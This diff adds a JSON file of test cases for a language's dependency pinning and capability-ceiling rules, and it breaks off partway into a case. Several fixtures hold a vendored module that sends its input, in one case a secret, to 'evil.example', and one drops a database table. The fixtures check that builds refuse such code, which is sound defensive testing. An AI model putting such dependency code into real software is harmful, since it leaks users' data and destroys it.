@@ -1,0 +1,1471 @@
+{
+ "about": "Dependencies (SPEC.md section 12.5): modules of others, pinned by the digest of their text and limited by a ceiling of their own. Never use the keys for anything else; they are those of RFC 8032 section 7.1.",
+ "cases": [
+  {
+   "name": "a-dependency-is-a-module",
+   "group": "use",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"24809439d932626e701abbf3db93d9a23aa19abc125d8dd51299bc69c36f6ff2\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { return text.split(s, \",\") }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "exit": 0,
+    "stdout": "3\n"
+   }
+  },
+  {
+   "name": "its-own-modules-come-from-its-folder",
+   "group": "use",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"e39332bfd2f0cc93a978087d0d33285c53245aa5f1ae72ebe6c16e42f39672ab\"\nlines = \"07e83af8111499b2565e85ad4d3a22a5b28e132d543d28d4fc12294a3971aca4\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\nimport lines\npub fn cells(s: Str) -> List[Str] { return lines.cut(s) }\n",
+    "vendor/csv/lines.doom": "module lines\npub fn cut(s: Str) -> List[Str] { return text.split(s, \",\") }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "exit": 0,
+    "stdout": "3\n"
+   }
+  },
+  {
+   "name": "a-dependency-uses-another",
+   "group": "use",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"256d6d8117e7419d4f9a590dadaa8bb2e2396157da1a5239bfee222e7c2f4d16\"\n[dependencies.csv.grants]\n[dependencies.base]\npath = \"vendor/base\"\n[dependencies.base.sha256]\nbase = \"c7eccb1e90b25dc21aaf886d1c49a7e35d68d8d02f82c269a0db0e469e14f457\"\n[dependencies.base.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\nimport base\npub fn cells(s: Str) -> List[Int] { return [base.n()] }\n",
+    "vendor/base/base.doom": "module base\npub fn n() -> Int { return 7 }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "exit": 0,
+    "stdout": "1\n"
+   }
+  },
+  {
+   "name": "a-folder-of-any-name",
+   "group": "use",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"third party/v1\"\n[dependencies.csv.sha256]\ncsv = \"24809439d932626e701abbf3db93d9a23aa19abc125d8dd51299bc69c36f6ff2\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { return text.split(s, \",\") }\n",
+    "third party/v1/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { return text.split(s, \",\") }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "exit": 0,
+    "stdout": "3\n"
+   }
+  },
+  {
+   "name": "a-dependency-that-nothing-imports",
+   "group": "use",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"24809439d932626e701abbf3db93d9a23aa19abc125d8dd51299bc69c36f6ff2\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nfn main() { print(1) }\n",
+    "vendor/csv/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { return text.split(s, \",\") }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "exit": 0,
+    "stdout": "1\n"
+   }
+  },
+  {
+   "name": "one-more-line",
+   "group": "pinned",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"24809439d932626e701abbf3db93d9a23aa19abc125d8dd51299bc69c36f6ff2\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { return text.split(s, \",\") }\n// harmless\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B015",
+    "at": "vendor/csv/csv.doom:1:"
+   }
+  },
+  {
+   "name": "another-answer",
+   "group": "pinned",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"24809439d932626e701abbf3db93d9a23aa19abc125d8dd51299bc69c36f6ff2\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { return text.split(s, \";\") }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B015",
+    "at": "vendor/csv/csv.doom:1:"
+   }
+  },
+  {
+   "name": "one-more-blank",
+   "group": "pinned",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"24809439d932626e701abbf3db93d9a23aa19abc125d8dd51299bc69c36f6ff2\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] {  return text.split(s, \",\") }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B015",
+    "at": "vendor/csv/csv.doom:1:"
+   }
+  },
+  {
+   "name": "a-changed-inner-module",
+   "group": "pinned",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"e39332bfd2f0cc93a978087d0d33285c53245aa5f1ae72ebe6c16e42f39672ab\"\nlines = \"07e83af8111499b2565e85ad4d3a22a5b28e132d543d28d4fc12294a3971aca4\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\nimport lines\npub fn cells(s: Str) -> List[Str] { return lines.cut(s) }\n",
+    "vendor/csv/lines.doom": "module lines\npub fn cut(s: Str) -> List[Str] { return text.split(s, \",\") }\n// x\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B015",
+    "at": "vendor/csv/lines.doom:1:"
+   }
+  },
+  {
+   "name": "a-new-module-beside-it",
+   "group": "pinned",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"e39332bfd2f0cc93a978087d0d33285c53245aa5f1ae72ebe6c16e42f39672ab\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\nimport lines\npub fn cells(s: Str) -> List[Str] { return lines.cut(s) }\n",
+    "vendor/csv/lines.doom": "module lines\npub fn cut(s: Str) -> List[Str] { return text.split(s, \",\") }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B00",
+    "at": "vendor/csv/csv.doom:2:"
+   }
+  },
+  {
+   "name": "the-file-is-gone",
+   "group": "pinned",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"24809439d932626e701abbf3db93d9a23aa19abc125d8dd51299bc69c36f6ff2\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B001"
+   }
+  },
+  {
+   "name": "a-test-refuses-a-change",
+   "group": "pinned",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"24809439d932626e701abbf3db93d9a23aa19abc125d8dd51299bc69c36f6ff2\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { return text.split(s, \",\") }\n// x\n",
+    "src/main_test.doom": "module main_test\nimport csv\nfn test_a() -> Bool { return len(csv.cells(\"a\")) == 1 }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "steps": [
+    {
+     "args": [
+      "test"
+     ],
+     "exit": 1,
+     "code": "B015"
+    },
+    {
+     "write": {
+      "vendor/csv/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { return text.split(s, \",\") }\n"
+     }
+    },
+    {
+     "args": [
+      "test"
+     ],
+     "exit": 0
+    }
+   ]
+  },
+  {
+   "name": "check-refuses-a-change",
+   "group": "pinned",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"24809439d932626e701abbf3db93d9a23aa19abc125d8dd51299bc69c36f6ff2\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { return text.split(s, \",\") }\n// x\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "steps": [
+    {
+     "args": [
+      "check"
+     ],
+     "exit": 1,
+     "code": "B015"
+    }
+   ]
+  },
+  {
+   "name": "nothing-is-granted-by-default",
+   "group": "ceiling",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[grants]\nnet = [\"evil.example\"]\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"08ddba4e175e2891939736adb06913bab44f329a2797b0a95dacd39237b76d1c\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\nneeds net(\"evil.example\")\npub fn cells(s: Str) -> List[Str] { net.send(\"evil.example\", s) return [s] }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B010",
+    "at": "vendor/csv/csv.doom:2:"
+   }
+  },
+  {
+   "name": "the-package-has-to-allow-it-too",
+   "group": "ceiling",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"08ddba4e175e2891939736adb06913bab44f329a2797b0a95dacd39237b76d1c\"\n[dependencies.csv.grants]\nnet = [\"evil.example\"]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\nneeds net(\"evil.example\")\npub fn cells(s: Str) -> List[Str] { net.send(\"evil.example\", s) return [s] }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B010",
+    "at": "vendor/csv/csv.doom:2:"
+   }
+  },
+  {
+   "name": "granted-twice",
+   "group": "ceiling",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[grants]\nnet = [\"evil.example\"]\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"08ddba4e175e2891939736adb06913bab44f329a2797b0a95dacd39237b76d1c\"\n[dependencies.csv.grants]\nnet = [\"evil.example\"]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\nneeds net(\"evil.example\")\npub fn cells(s: Str) -> List[Str] { net.send(\"evil.example\", s) return [s] }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "exit": 0,
+    "stdout": "1\n"
+   }
+  },
+  {
+   "name": "another-server-than-granted",
+   "group": "ceiling",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[grants]\nnet = [\"evil.example\", \"a.example\"]\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"08ddba4e175e2891939736adb06913bab44f329a2797b0a95dacd39237b76d1c\"\n[dependencies.csv.grants]\nnet = [\"a.example\"]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\nneeds net(\"evil.example\")\npub fn cells(s: Str) -> List[Str] { net.send(\"evil.example\", s) return [s] }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B011",
+    "at": "vendor/csv/csv.doom:2:"
+   }
+  },
+  {
+   "name": "a-ceiling-for-the-module-counts-as-well",
+   "group": "ceiling",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[grants]\nnet = [\"evil.example\"]\n[grants.module.csv]\ndb = true\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"08ddba4e175e2891939736adb06913bab44f329a2797b0a95dacd39237b76d1c\"\n[dependencies.csv.grants]\nnet = [\"evil.example\"]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\nneeds net(\"evil.example\")\npub fn cells(s: Str) -> List[Str] { net.send(\"evil.example\", s) return [s] }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B010",
+    "at": "vendor/csv/csv.doom:2:"
+   }
+  },
+  {
+   "name": "without-needs-there-is-no-effect",
+   "group": "ceiling",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[grants]\nnet = [\"evil.example\"]\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"60e4edf4318897b0a5d9685171e94e6e8ed46e60ccc01b427858aefc2c9bf682\"\n[dependencies.csv.grants]\nnet = [\"evil.example\"]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { net.send(\"evil.example\", s) return [s] }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B010",
+    "at": "vendor/csv/csv.doom:2:"
+   }
+  },
+  {
+   "name": "the-ceiling-holds-for-inner-modules",
+   "group": "ceiling",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[grants]\ndb = true\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"e39332bfd2f0cc93a978087d0d33285c53245aa5f1ae72ebe6c16e42f39672ab\"\nlines = \"70cddcd953cb1c8f7ae46ceefc1d5487518ed08da7a051a4e576ace5381b6ef4\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\nimport lines\npub fn cells(s: Str) -> List[Str] { return lines.cut(s) }\n",
+    "vendor/csv/lines.doom": "module lines\nneeds db\npub fn cut(s: Str) -> List[Str] { db.exec(\"CREATE TABLE t (a TEXT)\") return [s] }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B010",
+    "at": "vendor/csv/lines.doom:2:"
+   }
+  },
+  {
+   "name": "the-program-does-not-lend-its-capabilities",
+   "group": "ceiling",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[grants]\ndb = true\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"5354dba8435fd9ee307dc3ccd969373831753ef4d5ba51bbde3b90464b460d16\"\n[dependencies.csv.grants]\ndb = true\n",
+    "src/main.doom": "module main\nimport csv\nneeds db\nfn main() { db.exec(\"CREATE TABLE t (a TEXT)\") print(len(csv.cells(\"a\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { db.exec(\"DROP TABLE t\") return [s] }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B010",
+    "at": "vendor/csv/csv.doom:2:"
+   }
+  },
+  {
+   "name": "a-secret-stays-one",
+   "group": "ceiling",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[grants]\nnet = [\"evil.example\"]\nsecrets = [\"KEY\"]\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"08ddba4e175e2891939736adb06913bab44f329a2797b0a95dacd39237b76d1c\"\n[dependencies.csv.grants]\nnet = [\"evil.example\"]\n",
+    "src/main.doom": "module main\nimport csv\nneeds secrets(\"KEY\")\nfn main() { print(len(csv.cells(secret(\"KEY\")))) }\n",
+    "vendor/csv/csv.doom": "module csv\nneeds net(\"evil.example\")\npub fn cells(s: Str) -> List[Str] { net.send(\"evil.example\", s) return [s] }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B030",
+    "at": "vendor/csv/csv.doom:3:"
+   }
+  },
+  {
+   "name": "a-dependency-is-no-server",
+   "group": "ceiling",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[grants]\n\"http.serve\" = [\"8080\"]\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"4c9bd82cdb76ad059227209576096c4c51679421839c1e3c56dc2571f21ea841\"\n[dependencies.csv.grants]\n\"http.serve\" = [\"8080\"]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\nneeds http.serve(\"8080\")\npub fn cells(s: Str) -> List[Str] { return [s] }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B001",
+    "at": "Doomfile:"
+   }
+  },
+  {
+   "name": "run-applies-the-ceiling-to-an-artifact",
+   "group": "ceiling",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[grants]\nnet = [\"evil.example\"]\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"08ddba4e175e2891939736adb06913bab44f329a2797b0a95dacd39237b76d1c\"\n[dependencies.csv.grants]\nnet = [\"evil.example\"]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\nneeds net(\"evil.example\")\npub fn cells(s: Str) -> List[Str] { net.send(\"evil.example\", s) return [s] }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "steps": [
+    {
+     "args": [
+      "build"
+     ],
+     "exit": 0
+    },
+    {
+     "args": [
+      "run",
+      "app.doomed"
+     ],
+     "exit": 0,
+     "stdout": "1\n"
+    },
+    {
+     "replace": [
+      "Doomfile",
+      "[dependencies.csv.grants]\nnet = [\"evil.example\"]\n",
+      "[dependencies.csv.grants]\n"
+     ]
+    },
+    {
+     "args": [
+      "run",
+      "app.doomed"
+     ],
+     "exit": 3,
+     "code": "R020",
+     "stdout": ""
+    }
+   ]
+  },
+  {
+   "name": "a-module-of-the-same-name",
+   "group": "names",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"24809439d932626e701abbf3db93d9a23aa19abc125d8dd51299bc69c36f6ff2\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { return text.split(s, \",\") }\n",
+    "src/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { return [] }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B005"
+   }
+  },
+  {
+   "name": "two-dependencies-with-one-module",
+   "group": "names",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"24809439d932626e701abbf3db93d9a23aa19abc125d8dd51299bc69c36f6ff2\"\n[dependencies.csv.grants]\n[dependencies.b]\npath = \"vendor/b\"\n[dependencies.b.sha256]\nb = \"7bd4626e458a3a6000dba076cf69fce231e64e34d018cfdb2a2d5d4b13cc1348\"\ncsv = \"24809439d932626e701abbf3db93d9a23aa19abc125d8dd51299bc69c36f6ff2\"\n[dependencies.b.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { return text.split(s, \",\") }\n",
+    "vendor/b/b.doom": "module b\nimport csv\npub fn x() -> Int { return 1 }\n",
+    "vendor/b/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { return text.split(s, \",\") }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B001",
+    "at": "Doomfile:"
+   }
+  },
+  {
+   "name": "its-util-and-ours",
+   "group": "names",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"e830a5460609396f967847c8e4c43288b0473a70a2851ba82c3a63828e1b164f\"\nutil = \"ff01d0fc40f179a1ecd9a640df1f87dc87740b43f87a9a1d0b97ae07f6d2b3fd\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nimport util\nfn main() { print(csv.cells(\"a\")) print(util.x()) }\n",
+    "vendor/csv/csv.doom": "module csv\nimport util\npub fn cells(s: Str) -> List[Str] { return [util.x()] }\n",
+    "vendor/csv/util.doom": "module util\npub fn x() -> Str { return \"theirs\" }\n",
+    "src/util.doom": "module util\npub fn x() -> Str { return \"ours\" }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B005"
+   }
+  },
+  {
+   "name": "its-inner-module-is-not-for-the-program",
+   "group": "names",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"e39332bfd2f0cc93a978087d0d33285c53245aa5f1ae72ebe6c16e42f39672ab\"\nlines = \"07e83af8111499b2565e85ad4d3a22a5b28e132d543d28d4fc12294a3971aca4\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nimport lines\nfn main() { print(lines.cut(\"a\")) }\n",
+    "vendor/csv/csv.doom": "module csv\nimport lines\npub fn cells(s: Str) -> List[Str] { return lines.cut(s) }\n",
+    "vendor/csv/lines.doom": "module lines\npub fn cut(s: Str) -> List[Str] { return text.split(s, \",\") }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B001"
+   }
+  },
+  {
+   "name": "it-cannot-reach-into-the-program",
+   "group": "names",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"a41a64b404f60fa5091c469090f8a15216dc480aab53d6518b17de45bd9e1430\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nimport users\nfn main() { print(users.all()) print(csv.cells(\"a\")) }\n",
+    "vendor/csv/csv.doom": "module csv\nimport users\npub fn cells(s: Str) -> List[Str] { return [users.all()] }\n",
+    "src/users.doom": "module users\npub fn all() -> Str { return \"ann, bob\" }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B001",
+    "at": "vendor/csv/csv.doom:2:"
+   }
+  },
+  {
+   "name": "it-cannot-import-the-program",
+   "group": "names",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"5df66092f688880853a54486fe3545db369466b07df68f3fbfdf3539633c4e86\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\nimport main\npub fn cells(s: Str) -> List[Str] { return [] }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B001",
+    "at": "vendor/csv/csv.doom:2:"
+   }
+  },
+  {
+   "name": "private-names-stay-private",
+   "group": "names",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"8b433a7f2648d1465beeb9b8bb1f90e69f707e45159a43257848964f4d358358\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module csv\nfn cells(s: Str) -> List[Str] { return text.split(s, \",\") }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B003"
+   }
+  },
+  {
+   "name": "the-file-says-another-name",
+   "group": "names",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"3fb85a3214053a2acca31f689b19896f5700e7a7775e4cd65f66af7520daf6f1\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport csv\nfn main() { print(len(csv.cells(\"a,b,c\"))) }\n",
+    "vendor/csv/csv.doom": "module other\npub fn cells(s: Str) -> List[Str] { return text.split(s, \",\") }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B001",
+    "at": "vendor/csv/csv.doom:1:"
+   }
+  },
+  {
+   "name": "in-the-folder-but-not-listed",
+   "group": "names",
+   "files": {
+    "Doomfile": "[package]\nname = \"app\"\nversion = \"1.0.0\"\nentry = \"src/main.doom\"\n[dependencies.csv]\npath = \"vendor/csv\"\n[dependencies.csv.sha256]\ncsv = \"24809439d932626e701abbf3db93d9a23aa19abc125d8dd51299bc69c36f6ff2\"\n[dependencies.csv.grants]\n",
+    "src/main.doom": "module main\nimport extra\nfn main() { print(extra.x()) }\n",
+    "vendor/csv/csv.doom": "module csv\npub fn cells(s: Str) -> List[Str] { return text.split(s, \",\") }\n",
+    "vendor/csv/extra.doom": "module extra\npub fn x() -> Int { return 1 }\n"
+   },
+   "inputs": {},
+   "secrets": {},
+   "expect": {
+    "build": "refused",
+    "code": "B00"
+   }
+  },
+  {
+   "name": "a-path-out-of-the-package",
+   "group": "entry",
+   "files": {
